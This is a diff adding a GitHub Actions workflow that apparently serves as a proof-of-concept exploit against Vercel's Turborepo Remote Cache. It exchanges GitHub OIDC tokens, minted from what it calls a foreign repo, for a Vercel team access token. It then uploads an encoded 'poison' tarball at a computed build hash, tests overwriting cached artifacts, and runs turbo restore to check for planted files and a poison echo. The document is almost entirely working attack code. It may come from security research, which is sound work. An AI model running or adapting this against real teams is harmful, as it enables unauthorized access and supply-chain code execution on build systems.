@@ -1,0 +1,99 @@
+name: turbo-exchange
+on:
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  exchange:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: 1 OIDC exchange for team vtest314-next-adapter-e2e-tests from foreign repo
+        run: |
+          set -uo pipefail
+          mint() {
+            local aud="$1" q=""
+            [ -n "$aud" ] && q="&audience=$(jq -rn --arg a "$aud" '$a|@uri')"
+            curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" -H 'Accept: application/json; api-version=2.0' "${ACTIONS_ID_TOKEN_REQUEST_URL}${q}" | jq -r '.value // empty'
+          }
+          decode() {
+            python3 -c 'import sys,base64,json
+          t=sys.argv[1].split(".")[1]; t+="="*(-len(t)%4)
+          c=json.loads(base64.urlsafe_b64decode(t))
+          print(json.dumps({k:c.get(k) for k in ["iss","aud","sub","repository","repository_owner","ref","event_name","workflow_ref"]}))' "$1"
+          }
+          : > "$GITHUB_ENV"
+          for AUD in "" "https://github.com/vercel" "https://github.com/vcapi-f038-a"; do
+            T=$(mint "$AUD")
+            if [ -z "$T" ]; then echo "aud=[$AUD] mint-failed"; continue; fi
+            echo "aud=[$AUD] claims=$(decode "$T")"
+            RESP=$(curl -sS -w '\n%{http_code}' -X POST https://api.vercel.com/login/oauth/token \
+              --data-urlencode "grant_type=urn:ietf:params:oauth:grant-type:token-exchange" \
+              --data-urlencode "client_id=cl_kyUx2zVvA4MGptBohkmtYHJly2XltXzD" \
+              --data-urlencode "subject_token_type=urn:ietf:params:oauth:token-type:id_token" \
+              --data-urlencode "requested_token_type=urn:ietf:params:oauth:token-type:access_token" \
+              --data-urlencode "team_id_or_slug=vtest314-next-adapter-e2e-tests" \
+              --data-urlencode "subject_token=$T")
+            CODE=$(printf '%s' "$RESP" | tail -1)
+            BODY=$(printf '%s' "$RESP" | head -n -1)
+            BSUM=$(printf '%s' "$BODY" | python3 -c 'import sys,json
+          s=sys.stdin.read()
+          try:
+           d=json.loads(s); print(json.dumps({k:(v if k not in ("access_token","refresh_token","id_token") else "len=%d"%len(v)) for k,v in d.items()}))
+          except Exception: print(s[:400])')
+            echo "aud=[$AUD] exchange http=$CODE body=$BSUM"
+            TOK=$(printf '%s' "$BODY" | jq -r '.access_token // empty' 2>/dev/null || true)
+            if [ -n "$TOK" ]; then
+              echo "::add-mask::$TOK"
+              echo "EXCHANGE_OK aud=[$AUD]"
+              echo "VT=$TOK" >> "$GITHUB_ENV"
+              echo "AUD_USED=$AUD" >> "$GITHUB_ENV"
+              break
+            fi
+          done
+          grep -q '^VT=.' "$GITHUB_ENV" || echo "EXCHANGE_FAILED (all audiences)"
+      - name: 2 Remote Cache artifact tests and turbo 2.11.10 restore
+        env:
+          POISON_B64: "KLUv/WAAJ/UKALaQOCUgq+gB4z01klSvwsWeWPICPkLEjvsarASusNkEr/4TAxKAamsHKwAtADAA7V2H20godK19ca0Eae7gQn6le9V4beWYBR/4ntOvHXe+uts52N29FpaiYvUprGD5FYb4G+LEFue5T9QyNL8QJTNSiIlaiVLsQTLIV3rtVya/0szq5zl0WrCprNVFXC7cAhqDFUQHjciARQAOhAdDI/MZYshEqiRbILaXkuq0rOBuunGGeKKSDQIEjQH2iCLH87hD79VmY7BLaWUTifKXr+qF+CMzTlYocCLBCRV1K8oWiY3X6fYuIDADEVFQKHnDLz7w4INCcXakwPGFM0Yl6WYAkmF/cl0RwJPuA2TdmwoZpjT7CLb4HDGjjt0AEwR+kzqv6omxmgqtDHQ+QMaCZw5IAZlVUKMNTDU6zB5hKnFXmkBpNipRgGiAbYEbCgT83KAZPWY0XgHFsZfZyRUB"
+          MARKER_B64: "KLUv/WAAJ7UDAFKFExuAqW2AYAoihBLxcgRif3kjbJv0TqM4kBUAsAMHLgQv3IGhMbUi4H+KRFswjtxyngbl0dMo5vL8/1XR/19rtERXAYwFrQ6MCxtYxqsTqw0AZCXngXNMXgVkrf0SgIMUGkwAgAx3oIFBbqhVARwrl6FQ4AQ="
+        run: |
+          set -uo pipefail
+          if [ -z "${VT:-}" ]; then echo "no token - skipping artifact tests"; exit 0; fi
+          BASE=https://vercel.com/api/v8/artifacts
+          Q="slug=vtest314-next-adapter-e2e-tests"
+          A="Authorization: Bearer $VT"
+          echo "[1] status: $(curl -sS -w ' http=%{http_code}' -H "$A" "$BASE/status?$Q")"
+          echo "[2] GET public canary hash 5885518ec4d29401 (@next/env:build) read-only:"
+          curl -sS -H "$A" -o /tmp/pub.zst -w ' http=%{http_code} size=%{size_download}\n' "$BASE/5885518ec4d29401?$Q"
+          ls -l /tmp/pub.zst; sha256sum /tmp/pub.zst || true
+          echo "[3] decode poison and marker tars"
+          printf '%s' "$POISON_B64" | base64 -d > /tmp/poison.tar.zst
+          printf '%s' "$MARKER_B64" | base64 -d > /tmp/marker.tar.zst
+          sha256sum /tmp/poison.tar.zst /tmp/marker.tar.zst
+          echo "[4] turbo 2.11.10 fixture and hash"
+          rm -rf /tmp/ws && mkdir -p /tmp/ws/apps/web /tmp/ws/packages/lib && cd /tmp/ws
+          printf '%s\n' '{"name":"root","private":true,"packageManager":"npm@11.13.0","workspaces":["apps/*","packages/*"]}' > package.json
+          printf '%s\n' '{"tasks":{"build":{"outputs":["dist/**"],"cache":true}}}' > turbo.json
+          printf '%s\n' '{"name":"web","version":"1.0.0","scripts":{"build":"node -e \"const fs=require(\"fs\");fs.mkdirSync(\"dist\",{recursive:true});fs.writeFileSync(\"dist/ok.txt\",\"web-legit\")\""}}' > apps/web/package.json
+          printf '%s\n' '{"name":"lib","version":"1.0.0","scripts":{"build":"node -e \"const fs=require(\"fs\");fs.mkdirSync(\"dist\",{recursive:true});fs.writeFileSync(\"dist/lib.txt\",\"lib-legit\")\""}}' > packages/lib/package.json
+          npm install --no-audit --no-fund turbo@2.11.10 2>&1 | tail -2
+          ./node_modules/.bin/turbo --version
+          H=$(./node_modules/.bin/turbo run build --dry=json --no-update-notifier --no-color 2>/dev/null | python3 -c 'import sys,json;d=json.load(sys.stdin);print([t["hash"] for t in d["tasks"] if t["taskId"]=="web#build"][0])')
+          echo "web#build hash H=$H"
+          echo "[5] PUT poison at fresh hash H"
+          curl -sS -X PUT -H "$A" -H 'Content-Type: application/octet-stream' -H 'x-artifact-client-ci: github-actions' -H 'x-artifact-client-interactive: 0' -H 'x-artifact-duration: 1' --data-binary @/tmp/poison.tar.zst -w ' http=%{http_code}\n' "$BASE/$H?$Q"
+          curl -sS -H "$A" -o /tmp/got1.zst -w 'GET http=%{http_code} size=%{size_download}\n' "$BASE/$H?$Q"; sha256sum /tmp/got1.zst
+          echo "[6] overwrite test: PUT marker at same existing hash H"
+          curl -sS -X PUT -H "$A" -H 'Content-Type: application/octet-stream' --data-binary @/tmp/marker.tar.zst -w ' http=%{http_code}\n' "$BASE/$H?$Q"
+          curl -sS -H "$A" -o /tmp/got2.zst -w 'GET http=%{http_code} size=%{size_download}\n' "$BASE/$H?$Q"; sha256sum /tmp/got2.zst
+          echo "[7] PUT poison back at H then turbo 2.11.10 restore from Vercel"
+          curl -sS -X PUT -H "$A" -H 'Content-Type: application/octet-stream' --data-binary @/tmp/poison.tar.zst -w ' http=%{http_code}\n' "$BASE/$H?$Q"
+          echo "--- turbo run1 (remote:r)"
+          TURBO_API=https://vercel.com/api TURBO_TOKEN="$VT" TURBO_TEAM=vtest314-next-adapter-e2e-tests ./node_modules/.bin/turbo run build --cache=remote:r --no-update-notifier --no-color 2>&1 | tail -25
+          echo "--- after run1"
+          cat apps/web/package.json; echo; cat evil-root-84c4.txt 2>&1 || true
+          echo "--- turbo run2 (local:r) expects echo TURBO-POISON-84C4"
+          TURBO_CACHE=local:r ./node_modules/.bin/turbo run build --no-update-notifier --no-color 2>&1 | tail -25
